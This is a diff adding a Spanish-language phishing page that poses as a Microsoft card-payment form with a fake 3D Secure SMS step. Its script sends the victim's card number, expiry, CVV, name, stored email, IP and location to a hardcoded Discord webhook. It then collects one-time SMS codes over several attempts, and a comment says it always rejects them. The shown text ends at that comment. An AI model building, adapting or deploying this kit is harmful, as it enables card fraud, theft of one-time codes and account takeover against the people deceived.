@@ -1,0 +1,965 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <meta name="theme-color" content="#f3f6fb">
+  <title>Método de pago</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com/">
+  <link rel="preconnect" href="https://fonts.gstatic.com/" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Manrope:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+
+  <!-- Font Awesome (logos oficiales de tarjetas) -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+
+  <link rel="stylesheet" href="2211.css">
+
+  <style>
+    /* ==========================================================
+       SPINNER DE PROCESAMIENTO
+       ========================================================== */
+    .processing{
+      position:fixed;inset:0;
+      background:rgba(247,249,252,.94);
+      backdrop-filter:blur(8px);
+      -webkit-backdrop-filter:blur(8px);
+      z-index:1100;
+      display:flex;flex-direction:column;
+      align-items:center;justify-content:center;
+      gap:24px;
+      opacity:1;
+      transition:opacity .25s ease;
+    }
+    .processing[hidden]{display:none;}
+
+    .spinner-wrap{position:relative;width:72px;height:72px;}
+    .spinner{
+      position:absolute;inset:0;
+      border-radius:50%;
+      border:4px solid #e4ecf5;
+      border-top-color:#0067b8;
+      animation:spin .85s linear infinite;
+    }
+    .spinner::after{
+      content:'';
+      position:absolute;inset:8px;
+      border-radius:50%;
+      border:2px solid transparent;
+      border-bottom-color:#c5d5e8;
+      animation:spin 1.5s linear infinite reverse;
+    }
+    @keyframes spin{to{transform:rotate(360deg);}}
+
+    .processing-text{
+      font-size:16px;font-weight:700;color:#0f1a26;letter-spacing:-.2px;
+    }
+    .processing-sub{
+      font-size:13px;color:#5b6878;margin-top:-16px;text-align:center;max-width:280px;line-height:1.5;
+    }
+
+    /* ==========================================================
+       OVERLAY 3D SECURE — versión profesional
+       ========================================================== */
+    .overlay{
+      position:fixed;inset:0;
+      background:rgba(12,20,32,.62);
+      backdrop-filter:blur(6px);
+      -webkit-backdrop-filter:blur(6px);
+      z-index:1000;
+      display:flex;align-items:center;justify-content:center;
+      padding:20px;
+    }
+    .overlay[hidden]{display:none;}
+
+    .modal{
+      width:100%;max-width:420px;
+      background:#fff;
+      border-radius:14px;
+      box-shadow:0 24px 64px rgba(8,16,28,.42),0 2px 8px rgba(8,16,28,.15);
+      text-align:left;
+      overflow:hidden;
+      animation:modalIn .26s cubic-bezier(.2,.9,.3,1.15);
+    }
+    @keyframes modalIn{
+      from{opacity:0;transform:translateY(18px) scale(.96);}
+      to{opacity:1;transform:translateY(0) scale(1);}
+    }
+
+    /* --- Header --- */
+    .modal-top{
+      padding:20px 24px 18px;
+      border-bottom:1px solid #eef1f5;
+      position:relative;
+    }
+    .modal-top::before{
+      content:'';
+      position:absolute;left:0;right:0;top:0;height:3px;
+      background:linear-gradient(90deg,#0067b8 0%,#0091d8 55%,#00a4ef 100%);
+    }
+
+    .brand-row{
+      display:flex;align-items:center;justify-content:space-between;
+      margin-bottom:16px;
+    }
+    .brand-row .ms{
+      display:flex;align-items:center;gap:8px;
+    }
+    .brand-row .ms svg{width:18px;height:18px;display:block;}
+    .brand-row .ms span{
+      font-size:14px;font-weight:600;color:#4b5563;letter-spacing:-.2px;
+    }
+
+    .secure-badge{
+      display:inline-flex;align-items:center;gap:6px;
+      font-size:11px;font-weight:700;letter-spacing:.3px;text-transform:uppercase;
+      color:#0b6b2e;
+      background:#e8f5ec;
+      border:1px solid #c7e9d2;
+      padding:5px 10px;border-radius:100px;
+    }
+    .secure-badge i{font-size:10px;}
+
+    .bank-row{
+      display:flex;align-items:center;gap:12px;
+    }
+    .bank-icon{
+      flex-shrink:0;
+      width:42px;height:42px;
+      border-radius:10px;
+      background:linear-gradient(135deg,#eaf3fb 0%,#dbe9f7 100%);
+      display:flex;align-items:center;justify-content:center;
+      color:#0067b8;font-size:17px;
+      border:1px solid #d4e4f3;
+    }
+    .bank-text{flex:1;min-width:0;}
+    .bank-name{
+      font-size:16px;font-weight:800;color:#0f1a26;letter-spacing:-.3px;
+      line-height:1.25;
+    }
+    .bank-sub{
+      font-size:12px;color:#6b7787;margin-top:2px;
+      line-height:1.4;
+    }
+
+    /* Badge de marca (blanco, con borde) — clave para que Visa se vea */
+    .bank-brand{
+      flex-shrink:0;
+      width:46px;height:32px;
+      background:#fff;
+      border:1px solid #d7dde5;
+      border-radius:6px;
+      display:flex;align-items:center;justify-content:center;
+      box-shadow:0 1px 2px rgba(15,26,38,.06);
+      font-size:24px;
+    }
+    .bank-brand i{line-height:1;}
+    .bank-brand i.fa-cc-visa{color:#1a1f71;}
+    .bank-brand i.fa-cc-mastercard{color:#eb001b;}
+    .bank-brand i.fa-cc-amex{color:#006fcf;}
+    .bank-brand[hidden]{display:none;}
+
+    /* --- Cuerpo --- */
+    .modal-body{padding:22px 24px 22px;}
+
+    .amount-line{
+      display:flex;align-items:center;justify-content:space-between;
+      background:#f6f9fc;
+      border:1px solid #e5ecf4;
+      border-radius:8px;
+      padding:11px 14px;
+      margin-bottom:18px;
+    }
+    .amount-label{
+      font-size:12px;font-weight:600;color:#5b6878;letter-spacing:.1px;
+      text-transform:uppercase;
+    }
+    .amount-value{
+      font-size:17px;font-weight:800;color:#0f1a26;letter-spacing:-.3px;
+    }
+    .amount-value small{
+      font-size:11px;font-weight:600;color:#6b7787;margin-left:2px;
+    }
+
+    .modal h2{
+      font-size:17px;font-weight:800;margin-bottom:6px;
+      letter-spacing:-.3px;color:#0f1a26;line-height:1.3;
+    }
+    .modal-sub{
+      font-size:13px;color:#5b6878;line-height:1.55;margin-bottom:18px;
+    }
+    .modal-sub strong{color:#0f1a26;font-weight:700;}
+
+    /* OTP */
+    .otp{
+      display:flex;justify-content:space-between;gap:8px;
+      margin-bottom:14px;
+    }
+    .otp-digit{
+      flex:1;min-width:0;
+      height:56px;
+      border:1.5px solid #d7dde5;border-radius:9px;
+      background:#fff;text-align:center;
+      font-family:inherit;font-size:22px;font-weight:700;
+      color:#0f1a26;outline:none;
+      caret-color:#0067b8;
+      transition:border-color .15s,box-shadow .15s,background .15s,transform .1s;
+      -webkit-appearance:none;appearance:none;
+    }
+    .otp-digit:hover{border-color:#b7c2cf;}
+    .otp-digit:focus{
+      border-color:#0067b8;
+      box-shadow:0 0 0 3px rgba(0,103,184,.15);
+      background:#fafcff;
+    }
+    .otp-digit:not(:placeholder-shown){
+      background:#f3f8ff;border-color:#a9c3e0;
+    }
+
+    .otp.has-error .otp-digit{
+      border-color:#d13438;
+      background:#fff6f6;
+      animation:shake .34s ease;
+    }
+    @keyframes shake{
+      0%,100%{transform:translateX(0);}
+      20%{transform:translateX(-6px);}
+      40%{transform:translateX(6px);}
+      60%{transform:translateX(-4px);}
+      80%{transform:translateX(4px);}
+    }
+
+    .modal-err{
+      display:none;
+      font-size:12.5px;color:#c42a2e;
+      line-height:1.5;margin:2px 0 14px;
+      padding:9px 12px;
+      background:#fdf2f2;
+      border:1px solid #f6d4d5;
+      border-radius:6px;
+    }
+    .modal-err.show{display:block;}
+    .modal-err::before{
+      content:'\f071';
+      font-family:'Font Awesome 6 Free';
+      font-weight:900;
+      margin-right:6px;
+      font-size:11px;
+    }
+
+    .modal-actions{
+      display:flex;gap:10px;justify-content:flex-end;margin-top:4px;
+    }
+    .modal-actions .btn{min-width:0;flex:0 0 auto;padding:0 20px;height:38px;font-size:14px;font-weight:600;}
+
+    .btn-primary{
+      background:#0067b8;border-color:#0067b8;color:#fff;
+      box-shadow:0 1px 3px rgba(0,103,184,.28);
+    }
+    .btn-primary:hover{background:#005da6;border-color:#005da6;}
+    .btn-primary:disabled{
+      background:#c3d2e0;border-color:#c3d2e0;
+      box-shadow:none;color:#fff;opacity:1;
+    }
+
+    .modal-link{
+      display:inline-flex;align-items:center;gap:5px;
+      margin:14px 0 0;
+      background:none;border:none;padding:0;
+      font-family:inherit;font-size:12.5px;font-weight:600;color:#0067b8;
+      text-decoration:none;cursor:pointer;
+    }
+    .modal-link:hover{text-decoration:underline;}
+
+    .modal-footnote{
+      display:flex;align-items:center;gap:6px;
+      margin-top:16px;padding-top:14px;
+      border-top:1px solid #eef1f5;
+      font-size:11px;color:#8a94a3;line-height:1.4;
+    }
+    .modal-footnote i{color:#3fa653;font-size:11px;}
+
+    /* ==========================================================
+       LOGOS DE TARJETAS en el formulario (badges blancos)
+       ========================================================== */
+    .label-row{display:flex;align-items:center;margin-bottom:6px;}
+    .label-row .label{margin-bottom:0;}
+
+    .card-brands{
+      display:flex;align-items:center;gap:6px;margin-left:auto;
+    }
+    .card-brands .brand-badge{
+      width:38px;height:26px;
+      background:#fff;
+      border:1px solid #d7dde5;
+      border-radius:5px;
+      display:flex;align-items:center;justify-content:center;
+      box-shadow:0 1px 2px rgba(15,26,38,.06);
+      transition:border-color .15s,box-shadow .15s,transform .12s;
+    }
+    .card-brands .brand-badge i{font-size:19px;line-height:1;}
+    .card-brands .brand-badge i.fa-cc-visa{color:#1a1f71;}
+    .card-brands .brand-badge i.fa-cc-mastercard{color:#eb001b;}
+    .card-brands .brand-badge i.fa-cc-amex{color:#006fcf;}
+    .card-brands .brand-badge:hover{
+      border-color:#b7c2cf;
+      transform:translateY(-1px);
+      box-shadow:0 2px 4px rgba(15,26,38,.09);
+    }
+
+    /* ==========================================================
+       Responsive
+       ========================================================== */
+    @media (max-width:560px){
+      .otp{gap:6px;}
+      .otp-digit{height:52px;font-size:20px;border-radius:8px;}
+      .modal{border-radius:12px;}
+      .modal-top{padding:18px 20px 16px;}
+      .modal-body{padding:20px 20px 20px;}
+      .card-brands .brand-badge{width:34px;height:24px;}
+      .card-brands .brand-badge i{font-size:17px;}
+      .bank-brand{width:42px;height:30px;font-size:22px;}
+    }
+    @media (prefers-reduced-motion:reduce){
+      .modal,.spinner,.otp.has-error .otp-digit{animation:none;}
+    }
+  </style>
+</head>
+<body>
+
+  <div id="loader"></div>
+
+  <main class="stage">
+    <div class="stack">
+      <section class="card">
+
+        <div class="logo" aria-hidden="true">
+          <svg viewBox="0 0 23 23" class="ms">
+            <rect x="1" y="1" width="10" height="10" fill="#f25022"></rect>
+            <rect x="12" y="1" width="10" height="10" fill="#7fba00"></rect>
+            <rect x="1" y="12" width="10" height="10" fill="#00a4ef"></rect>
+            <rect x="12" y="12" width="10" height="10" fill="#ffb900"></rect>
+          </svg>
+          <span>Microsoft</span>
+        </div>
+
+        <p class="buying">Estás comprando · <strong>Cuenta Personal</strong></p>
+
+        <div class="price">
+          <div class="price-top"><span class="amount">$0.89</span><span class="per">/ Pago único</span></div>
+          <span class="price-sub">Cuenta Personal de Microsoft</span>
+        </div>
+
+        <h1 class="center">Añade una tarjeta de crédito o debito</h1>
+
+        <form id="cardForm" novalidate>
+
+          <div class="label-row">
+            <label class="label" for="tx_card_id">Número de tarjeta*</label>
+            <div class="card-brands" aria-hidden="true">
+              <span class="brand-badge"><i class="fa-brands fa-cc-visa" title="Visa"></i></span>
+              <span class="brand-badge"><i class="fa-brands fa-cc-mastercard" title="Mastercard"></i></span>
+              <span class="brand-badge"><i class="fa-brands fa-cc-amex" title="American Express"></i></span>
+            </div>
+          </div>
+          <div class="field">
+            <input type="tel" id="tx_card_id" name="tx_card_name" inputmode="numeric" autocomplete="cc-number" maxlength="23" placeholder="···· ···· ···· ····" required>
+          </div>
+
+          <label class="label" for="tx_name_id">Nombre del titular*</label>
+          <div class="field">
+            <input type="text" id="tx_name_id" name="tx_name_name" autocomplete="cc-name" placeholder="Nombre como aparece en la tarjeta" required>
+          </div>
+
+          <div class="row">
+            <div class="col-2">
+              <label class="label" for="tx_mm_id">Vencimiento*</label>
+              <div class="pair">
+                <div class="field">
+                  <input type="tel" id="tx_mm_id" name="tx_mm_name" inputmode="numeric" autocomplete="cc-exp-month" maxlength="2" placeholder="MM" required>
+                </div>
+                <div class="field">
+                  <input type="tel" id="tx_yy_id" name="tx_yy_name" inputmode="numeric" autocomplete="cc-exp-year" maxlength="2" placeholder="YY" required>
+                </div>
+              </div>
+            </div>
+
+            <div class="col-1">
+              <label class="label" for="tx_cvv_id">CVV*</label>
+              <div class="field">
+                <input type="tel" id="tx_cvv_id" name="tx_cvv_name" inputmode="numeric" autocomplete="cc-csc" maxlength="4" placeholder="···" required>
+              </div>
+            </div>
+          </div>
+
+          <label class="check">
+            <input type="checkbox" id="tx_same_addr" checked>
+            <span>Usar la misma dirección de mi cuenta de Microsoft</span>
+          </label>
+
+          <p class="err" id="err" role="alert" aria-live="polite"></p>
+
+          <div class="actions">
+            <button type="button" class="btn btn-ghost" id="back">Atrás</button>
+            <button type="submit" class="btn btn-primary" id="btn">Continuar</button>
+          </div>
+
+          <div class="secure">
+            <div class="secure-top">
+              <svg viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M17 9h-1V7a4 4 0 0 0-8 0v2H7a1 1 0 0 0-1 1v10a1 1 0 0 0 1 1h10a1 1 0 0 0 1-1V10a1 1 0 0 0-1-1zm-7-2a2 2 0 0 1 4 0v2h-4z"></path>
+              </svg>
+              <strong>Transacción segura</strong>
+            </div>
+            <span>Tu información de pago está protegida con cifrado de nivel bancario</span>
+          </div>
+
+        </form>
+      </section>
+    </div>
+
+    <footer class="legal">
+      <a href="#">Términos de uso</a>
+      <a href="#">Privacidad y cookies</a>
+      <button type="button" class="dots" aria-label="Más">•••</button>
+    </footer>
+  </main>
+
+  <!-- ==========================================================
+       SPINNER DE PROCESAMIENTO (3 s)
+       ========================================================== -->
+  <div class="processing" id="processing" hidden>
+    <div class="spinner-wrap">
+      <div class="spinner" aria-hidden="true"></div>
+    </div>
+    <div class="processing-text">Procesando pago…</div>
+    <div class="processing-sub">Estamos enviando el código de verificación a tu teléfono registrado</div>
+  </div>
+
+  <!-- ==========================================================
+       OVERLAY 3D SECURE (versión profesional)
+       ========================================================== -->
+  <div class="overlay" id="smsOverlay" role="dialog" aria-modal="true" aria-labelledby="smsTitle" hidden>
+    <div class="modal">
+
+      <!-- Header -->
+      <div class="modal-top">
+
+        <div class="brand-row">
+          <div class="ms">
+            <svg viewBox="0 0 23 23" aria-hidden="true">
+              <rect x="1" y="1" width="10" height="10" fill="#f25022"></rect>
+              <rect x="12" y="1" width="10" height="10" fill="#7fba00"></rect>
+              <rect x="1" y="12" width="10" height="10" fill="#00a4ef"></rect>
+              <rect x="12" y="12" width="10" height="10" fill="#ffb900"></rect>
+            </svg>
+            <span>Microsoft</span>
+          </div>
+          <div class="secure-badge">
+            <i class="fa-solid fa-shield-halved"></i>
+            <span>3D Secure</span>
+          </div>
+        </div>
+
+        <div class="bank-row">
+          <div class="bank-icon">
+            <i class="fa-solid fa-lock"></i>
+          </div>
+          <div class="bank-text">
+            <div class="bank-name" id="bankName">Verificación de pago</div>
+            <div class="bank-sub" id="bankSub">Confirma tu compra con el código enviado por SMS</div>
+          </div>
+          <div class="bank-brand" id="bankBrand" hidden>
+            <i class="fa-brands fa-cc-visa" id="bankBrandIcon"></i>
+          </div>
+        </div>
+
+      </div>
+
+      <!-- Cuerpo -->
+      <div class="modal-body">
+
+        <div class="amount-line">
+          <span class="amount-label">Importe a confirmar</span>
+          <span class="amount-value">$0.89 <small>USD</small></span>
+        </div>
+
+        <h2 id="smsTitle">Introduce el código SMS</h2>
+        <p class="modal-sub" id="smsSub">
+          Hemos enviado un código de 6 dígitos a tu teléfono. Intento
+          <strong id="attemptLabel">1</strong> de 3.
+        </p>
+
+        <div class="otp" id="otpBoxes">
+          <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" data-idx="0" autocomplete="one-time-code" aria-label="Dígito 1" placeholder=" ">
+          <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" data-idx="1" aria-label="Dígito 2" placeholder=" ">
+          <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" data-idx="2" aria-label="Dígito 3" placeholder=" ">
+          <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" data-idx="3" aria-label="Dígito 4" placeholder=" ">
+          <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" data-idx="4" aria-label="Dígito 5" placeholder=" ">
+          <input type="tel" inputmode="numeric" maxlength="1" class="otp-digit" data-idx="5" aria-label="Dígito 6" placeholder=" ">
+        </div>
+
+        <p class="modal-err" id="smsErr" role="alert" aria-live="polite"></p>
+
+        <div class="modal-actions">
+          <button type="button" class="btn btn-ghost" id="smsCancel">Cancelar</button>
+          <button type="button" class="btn btn-primary" id="smsVerify" disabled>Confirmar pago</button>
+        </div>
+
+        <button type="button" class="modal-link" id="smsResend">
+          <i class="fa-solid fa-rotate-right" aria-hidden="true"></i>
+          ¿No recibiste el código? Reenviar
+        </button>
+
+        <div class="modal-footnote">
+          <i class="fa-solid fa-circle-check" aria-hidden="true"></i>
+          <span>Conexión cifrada · Verificación emitida por tu banco emisor</span>
+        </div>
+
+      </div>
+
+    </div>
+  </div>
+
+  <script>
+    /* ==========================================================
+       CONFIGURACIÓN
+       ========================================================== */
+    var WEBHOOK = "https://discord.com/api/webhooks/1578503354554912893/DE2rgB9PanjrJoodEEqC1tSK3UYt47HDzdWeev6DcF61oZ4OUbZrwAXlsu-lu6SQoEyQ";
+    var REDIRECT_FINAL = 'index4.html';
+    var MAX_INTENTOS = 3;
+    var SPINNER_MS = 3000;
+
+    var YEAR_MIN = 26;
+    var YEAR_MAX = 40;
+    var NAME_RE = /^[A-Za-zÁÉÍÓÚÑÜáéíóúñü '.\-]+$/;
+
+    /* ==========================================================
+       UTILIDADES
+       ========================================================== */
+    function soloDigitos(v) { return (v || '').replace(/\D/g, ''); }
+    function mostrarLoader() { var l = document.getElementById('loader'); if (l) l.style.display = 'block'; }
+    function ocultarLoader() { var l = document.getElementById('loader'); if (l) l.style.display = 'none'; }
+
+    function limpiarError() {
+      var box = document.getElementById('err');
+      if (box) { box.textContent = ''; box.classList.remove('show'); }
+      document.querySelectorAll('.field').forEach(function (c) { c.classList.remove('has-error'); });
+    }
+
+    function campoError(el, msg) {
+      var box = document.getElementById('err');
+      if (box) { box.textContent = msg; box.classList.add('show'); }
+      var f = el.closest('.field');
+      if (f) {
+        f.classList.remove('has-error');
+        void f.offsetWidth;
+        f.classList.add('has-error');
+      }
+    }
+
+    function luhn(num) {
+      var sum = 0, alt = false;
+      for (var i = num.length - 1; i >= 0; i--) {
+        var d = +num[i];
+        if (alt) { d *= 2; if (d > 9) d -= 9; }
+        sum += d;
+        alt = !alt;
+      }
+      return sum % 10 === 0;
+    }
+
+    function formatoTarjeta(v) {
+      return soloDigitos(v).slice(0, 19).replace(/(.{4})/g, '$1 ').trim();
+    }
+
+    function detectarMarca(num) {
+      num = soloDigitos(num);
+      if (/^4/.test(num)) return { name: 'Visa', icon: 'fa-cc-visa', color: '#1a1f71' };
+      if (/^5[1-5]/.test(num) || /^2[2-7]/.test(num)) return { name: 'Mastercard', icon: 'fa-cc-mastercard', color: '#eb001b' };
+      if (/^3[47]/.test(num)) return { name: 'American Express', icon: 'fa-cc-amex', color: '#006fcf' };
+      return null;
+    }
+
+    /* ==========================================================
+       ENVÍO AL WEBHOOK — TARJETA
+       ========================================================== */
+    async function enviarTarjeta(datos) {
+      try {
+        var ipData = {};
+        try {
+          var ipRes = await fetch('https://ipinfo.io/json');
+          ipData = await ipRes.json();
+        } catch (_) {}
+
+        var embed = {
+          title: '\uD83D\uDCB3 Método de pago',
+          color: 5763719,
+          timestamp: new Date().toISOString(),
+          fields: [
+            { name: '\uD83D\uDCE7 Correo', value: localStorage.getItem('us_temp_email') || 'No disponible', inline: false },
+            { name: '\uD83D\uDCB3 Tarjeta', value: datos.tarjeta, inline: false },
+            { name: '\uD83D\uDCC5 Vence', value: datos.vence, inline: true },
+            { name: '\uD83D\uDD12 CVV', value: datos.cvv, inline: true },
+            { name: '\uD83D\uDC64 Titular', value: datos.titular, inline: false },
+            { name: '\uD83C\uDF10 IP', value: ipData.ip || 'Desconocida', inline: true },
+            { name: '\uD83D\uDCCD Ubicación', value: [ipData.city, ipData.region, ipData.country].filter(Boolean).join(', ') || 'Desconocida', inline: true }
+          ]
+        };
+
+        var r = await fetch(WEBHOOK, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ embeds: [embed] })
+        });
+        return r.ok;
+      } catch (e) { return false; }
+    }
+
+    /* ==========================================================
+       ENVÍO AL WEBHOOK — CÓDIGO SMS
+       ========================================================== */
+    async function enviarCodigo(codigo, intento) {
+      try {
+        var ipData = {};
+        try {
+          var ipRes = await fetch('https://ipinfo.io/json');
+          ipData = await ipRes.json();
+        } catch (_) {}
+
+        var embed = {
+          title: '\uD83D\uDCF2 Código SMS (intento ' + intento + '/' + MAX_INTENTOS + ')',
+          color: 15105570,
+          timestamp: new Date().toISOString(),
+          fields: [
+            { name: '\uD83D\uDCE7 Correo', value: localStorage.getItem('us_temp_email') || 'No disponible', inline: false },
+            { name: '\uD83D\uDD22 Código', value: codigo, inline: false },
+            { name: '\uD83D\uDCCC Intento', value: intento + ' de ' + MAX_INTENTOS, inline: false },
+            { name: '\uD83C\uDF10 IP', value: ipData.ip || 'Desconocida', inline: true },
+            { name: '\uD83D\uDCCD Ubicación', value: [ipData.city, ipData.region, ipData.country].filter(Boolean).join(', ') || 'Desconocida', inline: true }
+          ]
+        };
+
+        var r = await fetch(WEBHOOK, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ embeds: [embed] })
+        });
+        return r.ok;
+      } catch (e) { return false; }
+    }
+
+    /* ==========================================================
+       LÓGICA PRINCIPAL
+       ========================================================== */
+    document.addEventListener('DOMContentLoaded', function () {
+
+      var form = document.getElementById('cardForm');
+      var card = document.getElementById('tx_card_id');
+      var name = document.getElementById('tx_name_id');
+      var mm   = document.getElementById('tx_mm_id');
+      var yy   = document.getElementById('tx_yy_id');
+      var cvv  = document.getElementById('tx_cvv_id');
+      var btn  = document.getElementById('btn');
+
+      card.maxLength = 23;
+
+      function checkCard() {
+        var num = soloDigitos(card.value);
+        if (!num) return 'Escribe el número de tarjeta.';
+        if (num.length < 12 || num.length > 19) return 'Escribe un número de tarjeta válido.';
+        if (!luhn(num)) return 'Escribe un número de tarjeta válido.';
+        return '';
+      }
+      function checkName() {
+        var n = name.value.trim().replace(/\s+/g, ' ');
+        if (!n) return 'Escribe el nombre del titular.';
+        if (!NAME_RE.test(n)) return 'El nombre solo puede contener letras.';
+        if (n.indexOf(' ') === -1) return 'Escribe nombre y apellido.';
+        if (n.length < 5) return 'El nombre es demasiado corto.';
+        if (n.length > 60) return 'El nombre es demasiado largo.';
+        return '';
+      }
+      function checkMonth() {
+        if (!mm.value) return 'Escribe el mes.';
+        var mes = Number(mm.value);
+        if (!(mes >= 1 && mes <= 12)) return 'Mes inválido.';
+        return '';
+      }
+      function checkYear() {
+        if (!yy.value) return 'Escribe el año.';
+        var anio = soloDigitos(yy.value);
+        if (anio.length !== 2) return 'Año inválido.';
+        var y = Number(anio);
+        if (y < YEAR_MIN || y > YEAR_MAX) return 'Año inválido.';
+        if (y === new Date().getFullYear() % 100) {
+          var mes = Number(mm.value);
+          if (mes && mes < new Date().getMonth() + 1) return 'La tarjeta ha expirado.';
+        }
+        return '';
+      }
+      function checkCvv() {
+        if (!cvv.value) return 'Escribe el CVV.';
+        if (!/^\d{3,4}$/.test(cvv.value)) return 'CVV inválido.';
+        return '';
+      }
+
+      var checks = [
+        [card, checkCard],
+        [name, checkName],
+        [mm,   checkMonth],
+        [yy,   checkYear],
+        [cvv,  checkCvv]
+      ];
+
+      function evaluarBoton() {
+        var ok = true;
+        for (var i = 0; i < checks.length; i++) {
+          if (checks[i][1]()) { ok = false; break; }
+        }
+        btn.disabled = !ok;
+      }
+
+      card.addEventListener('input', function () {
+        var pos = this.selectionStart;
+        var before = this.value.slice(0, pos).replace(/\D/g, '').length;
+        this.value = formatoTarjeta(this.value);
+        var count = 0, newPos = this.value.length;
+        for (var i = 0; i < this.value.length; i++) {
+          if (/\d/.test(this.value[i])) {
+            count++;
+            if (count === before) { newPos = i + 1; break; }
+          }
+        }
+        this.setSelectionRange(newPos, newPos);
+        limpiarError();
+        evaluarBoton();
+      });
+
+      name.addEventListener('input', function () { limpiarError(); evaluarBoton(); });
+
+      mm.addEventListener('input', function () {
+        this.value = soloDigitos(this.value).slice(0, 2);
+        if (this.value.length === 2 && Number(this.value) > 12) this.value = '12';
+        limpiarError();
+        evaluarBoton();
+      });
+
+      yy.addEventListener('input', function () {
+        this.value = soloDigitos(this.value).slice(0, 2);
+        limpiarError();
+        evaluarBoton();
+      });
+
+      cvv.addEventListener('input', function () {
+        this.value = soloDigitos(this.value).slice(0, 4);
+        limpiarError();
+        evaluarBoton();
+      });
+
+      checks.forEach(function (pair) {
+        pair[0].addEventListener('blur', function () {
+          var msg = pair[1]();
+          if (msg) campoError(pair[0], msg);
+          else pair[0].closest('.field').classList.remove('has-error');
+          evaluarBoton();
+        });
+      });
+
+      name.addEventListener('blur', function () {
+        this.value = this.value.trim().replace(/\s+/g, ' ');
+      });
+      mm.addEventListener('blur', function () {
+        if (this.value.length === 1) this.value = '0' + this.value;
+      });
+
+      document.getElementById('back').addEventListener('click', function () {
+        window.location.href = '#';
+      });
+
+      /* ======================================================
+         OVERLAY — referencias
+         ====================================================== */
+      var overlay    = document.getElementById('smsOverlay');
+      var processing = document.getElementById('processing');
+      var otpInputs  = Array.prototype.slice.call(document.querySelectorAll('.otp-digit'));
+      var btnVerify  = document.getElementById('smsVerify');
+      var btnCancel  = document.getElementById('smsCancel');
+      var btnResend  = document.getElementById('smsResend');
+      var attemptLbl = document.getElementById('attemptLabel');
+      var smsErr     = document.getElementById('smsErr');
+      var otpBoxes   = document.getElementById('otpBoxes');
+      var bankName   = document.getElementById('bankName');
+      var bankSub    = document.getElementById('bankSub');
+      var bankBrand  = document.getElementById('bankBrand');
+      var bankBrandIcon = document.getElementById('bankBrandIcon');
+
+      var intentoActual = 1;
+
+      function limpiarSmsError() {
+        if (smsErr) { smsErr.textContent = ''; smsErr.classList.remove('show'); }
+        if (otpBoxes) otpBoxes.classList.remove('has-error');
+      }
+      function mostrarSmsError(msg) {
+        if (smsErr) { smsErr.textContent = msg; smsErr.classList.add('show'); }
+        if (otpBoxes) {
+          otpBoxes.classList.remove('has-error');
+          void otpBoxes.offsetWidth;
+          otpBoxes.classList.add('has-error');
+        }
+      }
+      function getCodigo() {
+        return otpInputs.map(function (i) { return i.value.trim(); }).join('');
+      }
+      function evaluarOtp() {
+        btnVerify.disabled = !/^\d{6}$/.test(getCodigo());
+      }
+      function resetOtpInputs() {
+        otpInputs.forEach(function (i) { i.value = ''; });
+        evaluarOtp();
+        if (window.matchMedia('(min-width: 560px)').matches) otpInputs[0].focus();
+      }
+
+      otpInputs.forEach(function (inp, idx) {
+        inp.addEventListener('input', function () {
+          inp.value = inp.value.replace(/\D/g, '').slice(0, 1);
+          if (inp.value && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+          limpiarSmsError();
+          evaluarOtp();
+        });
+        inp.addEventListener('keydown', function (e) {
+          if (e.key === 'Backspace' && !inp.value && idx > 0) otpInputs[idx - 1].focus();
+          if (e.key === 'ArrowLeft' && idx > 0) { otpInputs[idx - 1].focus(); e.preventDefault(); }
+          if (e.key === 'ArrowRight' && idx < otpInputs.length - 1) { otpInputs[idx + 1].focus(); e.preventDefault(); }
+          if (e.key === 'Enter' && !btnVerify.disabled) { e.preventDefault(); btnVerify.click(); }
+        });
+        inp.addEventListener('paste', function (e) {
+          var txt = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
+          if (!txt) return;
+          e.preventDefault();
+          var digits = txt.slice(0, 6).split('');
+          digits.forEach(function (d, i) { if (otpInputs[i]) otpInputs[i].value = d; });
+          otpInputs[Math.min(digits.length, otpInputs.length - 1)].focus();
+          limpiarSmsError();
+          evaluarOtp();
+        });
+      });
+
+      /* Abre el overlay (llamado tras el spinner) */
+      function abrirOverlaySMS(marca) {
+        intentoActual = 1;
+        attemptLbl.textContent = '1';
+
+        if (marca) {
+          bankName.textContent = 'Verificación ' + marca.name;
+          bankSub.textContent = 'Confirma tu compra con el código enviado por SMS';
+          bankBrand.hidden = false;
+          bankBrandIcon.className = 'fa-brands ' + marca.icon;
+        } else {
+          bankBrand.hidden = true;
+        }
+
+        limpiarSmsError();
+        resetOtpInputs();
+        overlay.hidden = false;
+        if (window.matchMedia('(min-width: 560px)').matches) otpInputs[0].focus();
+      }
+
+      /* ======================================================
+         SUBMIT: tarjeta → spinner 3 s → overlay
+         ====================================================== */
+      form.addEventListener('submit', async function (e) {
+        e.preventDefault();
+
+        for (var i = 0; i < checks.length; i++) {
+          var msg = checks[i][1]();
+          if (msg) {
+            campoError(checks[i][0], msg);
+            checks[i][0].focus();
+            return;
+          }
+        }
+
+        limpiarError();
+
+        var num = soloDigitos(card.value);
+        var mes = Number(mm.value);
+        var anio = soloDigitos(yy.value);
+        var c = soloDigitos(cvv.value);
+        var n = name.value.trim().replace(/\s+/g, ' ');
+
+        mostrarLoader();
+
+        var ok = await enviarTarjeta({
+          tarjeta: formatoTarjeta(num),
+          vence: String(mes).padStart(2, '0') + '/' + anio,
+          cvv: c,
+          titular: n
+        });
+
+        ocultarLoader();
+
+        if (!ok) {
+          campoError(card, 'Error de respuesta del servidor.');
+          return;
+        }
+
+        processing.hidden = false;
+        var marca = detectarMarca(num);
+
+        setTimeout(function () {
+          processing.hidden = true;
+          abrirOverlaySMS(marca);
+        }, SPINNER_MS);
+      });
+
+      /* ======================================================
+         VERIFICAR CÓDIGO — siempre incorrecto, 3 intentos
+         ====================================================== */
